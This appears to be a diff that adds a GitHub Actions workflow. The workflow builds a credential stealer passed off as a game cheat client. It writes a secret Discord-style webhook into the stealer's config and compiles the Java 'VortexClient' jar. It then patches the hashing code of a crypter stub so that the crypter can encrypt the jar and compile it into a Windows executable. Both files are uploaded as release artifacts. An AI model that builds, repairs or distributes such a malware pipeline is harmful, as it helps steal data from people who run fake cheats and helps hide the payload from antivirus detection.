@@ -1,0 +1,49 @@
+name: build-vortex-fixed
+on:
+  workflow_dispatch:
+jobs:
+  build:
+    runs-on: windows-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-java@v4
+        with: { distribution: temurin, java-version: '21' }
+      - uses: actions/setup-python@v5
+        with: { python-version: '3.12' }
+      - uses: ilammy/msvc-dev-cmd@v1
+      - name: Bake webhook
+        env:
+          VORTEX_WEBHOOK: ${{ secrets.VORTEX_WEBHOOK }}
+        run: |
+          $p='stealer/src/cheat/Config.java'
+          (Get-Content $p -Raw).Replace('VORTEX_WEBHOOK',$env:VORTEX_WEBHOOK.Trim()) | Set-Content $p -NoNewline -Encoding UTF8
+      - name: Build jar
+        shell: cmd
+        run: |
+          cd stealer
+          if not exist build\classes mkdir build\classes
+          javac -encoding UTF-8 -d build\classes src\cheat\*.java
+          jar --create --file build\VortexClient.jar --main-class cheat.ClientMain -C build\classes .
+      - name: Fix crypter sources
+        shell: pwsh
+        run: |
+          $b='crypter/build.py'
+          (Get-Content $b -Raw).Replace('stub_generated.cpp','stub.cpp') | Set-Content $b -NoNewline -Encoding UTF8
+          $s='crypter/stub.cpp'
+          $c=Get-Content $s -Raw
+          $c=$c.Replace('uint8_t kpad[64]{}, ipad[64], opad[64], ih[32], oh[32], full[96];','uint8_t kpad[64]{}, ipad[64], opad[64], ih[32], oh[32];')
+          $c=[regex]::Replace($c,'memcpy\(full, ipad, 64\); memcpy\(full \+ 64, msg, len\);','Sha256 h1; h1.update(ipad, 64); h1.update(msg, len);')
+          $c=[regex]::Replace($c,'sha256\(full, 64 \+ len, ih\);','h1.final(ih);')
+          $c=[regex]::Replace($c,'memcpy\(full, opad, 64\); memcpy\(full \+ 64, ih, 32\);','Sha256 h2; h2.update(opad, 64); h2.update(ih, 32);')
+          $c=[regex]::Replace($c,'sha256\(full, 96, oh\);','h2.final(oh);')
+          $c=$c.Replace('DWORD sz = sizeof(ver);','DWORD sz = MAX_PATH;')
+          Set-Content $s $c -NoNewline -Encoding UTF8
+      - name: Encrypt and compile exe
+        shell: pwsh
+        run: python crypter/build.py
+      - uses: actions/upload-artifact@v4
+        with:
+          name: vortex-client-fixed
+          path: |
+            stealer/build/VortexClient.jar
+            crypter/VortexClient.exe
